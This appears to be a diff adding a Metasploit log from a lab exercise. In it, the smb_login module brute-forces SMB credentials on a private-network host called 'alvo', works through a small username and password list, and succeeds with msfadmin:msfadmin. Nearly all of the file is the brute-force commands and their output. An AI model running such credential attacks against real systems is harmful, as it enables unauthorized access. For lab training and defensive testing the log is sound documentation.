@@ -1,0 +1,61 @@
+[*] Processing /tmp/smblog.rc for ERB directives.
+resource (/tmp/smblog.rc)> spool /tmp/msf_smb_login.log
+[*] Spooling to file /tmp/msf_smb_login.log...
+resource (/tmp/smblog.rc)> use auxiliary/scanner/smb/smb_login
+[*] New in Metasploit 6.4 - The CreateSession option within this module can open an interactive session
+resource (/tmp/smblog.rc)> set RHOSTS alvo
+RHOSTS => alvo
+resource (/tmp/smblog.rc)> set USER_FILE /root/usuarios.txt
+USER_FILE => /root/usuarios.txt
+resource (/tmp/smblog.rc)> set PASS_FILE /root/senhas.txt
+PASS_FILE => /root/senhas.txt
+resource (/tmp/smblog.rc)> set STOP_ON_SUCCESS true
+STOP_ON_SUCCESS => true
+resource (/tmp/smblog.rc)> set THREADS 1
+THREADS => 1
+resource (/tmp/smblog.rc)> run
+[*] 172.18.0.2:445        - Starting SMB login bruteforce
+[-] 172.18.0.2:445        - Failed: '.\god:123456',
+[!] 172.18.0.2:445        - No active DB -- Credential data will not be saved!
+[-] 172.18.0.2:445        - Failed: '.\god:1234567',
+[-] 172.18.0.2:445        - Failed: '.\god:12345678',
+[-] 172.18.0.2:445        - Failed: '.\god:god',
+[-] 172.18.0.2:445        - Failed: '.\god:deus',
+[-] 172.18.0.2:445        - Failed: '.\god:password',
+[-] 172.18.0.2:445        - Failed: '.\god:senha',
+[-] 172.18.0.2:445        - Failed: '.\god:qwerty',
+[-] 172.18.0.2:445        - Failed: '.\god:msfadmin',
+[-] 172.18.0.2:445        - Failed: '.\deus:123456',
+[-] 172.18.0.2:445        - Failed: '.\deus:1234567',
+[-] 172.18.0.2:445        - Failed: '.\deus:12345678',
+[-] 172.18.0.2:445        - Failed: '.\deus:god',
+[-] 172.18.0.2:445        - Failed: '.\deus:deus',
+[-] 172.18.0.2:445        - Failed: '.\deus:password',
+[-] 172.18.0.2:445        - Failed: '.\deus:senha',
+[-] 172.18.0.2:445        - Failed: '.\deus:qwerty',
+[-] 172.18.0.2:445        - Failed: '.\deus:msfadmin',
+[-] 172.18.0.2:445        - Failed: '.\user:123456',
+[-] 172.18.0.2:445        - Failed: '.\user:1234567',
+[-] 172.18.0.2:445        - Failed: '.\user:12345678',
+[-] 172.18.0.2:445        - Failed: '.\user:god',
+[-] 172.18.0.2:445        - Failed: '.\user:deus',
+[-] 172.18.0.2:445        - Failed: '.\user:password',
+[-] 172.18.0.2:445        - Failed: '.\user:senha',
+[-] 172.18.0.2:445        - Failed: '.\user:qwerty',
+[-] 172.18.0.2:445        - Failed: '.\user:msfadmin',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:123456',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:1234567',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:12345678',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:god',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:deus',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:password',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:senha',
+[-] 172.18.0.2:445        - Failed: '.\msfadmin:qwerty',
+[+] 172.18.0.2:445        - Success: '.\msfadmin:msfadmin'
+[*] alvo:445              - Scanned 1 of 1 hosts (100% complete)
+[*] alvo:445              - Bruteforce completed, 1 credential was successful.
+[*] alvo:445              - You can open an SMB session with these credentials and CreateSession set to true
+[*] Auxiliary module execution completed
+resource (/tmp/smblog.rc)> spool off
+[*] Spooling is now disabled
+resource (/tmp/smblog.rc)> exit
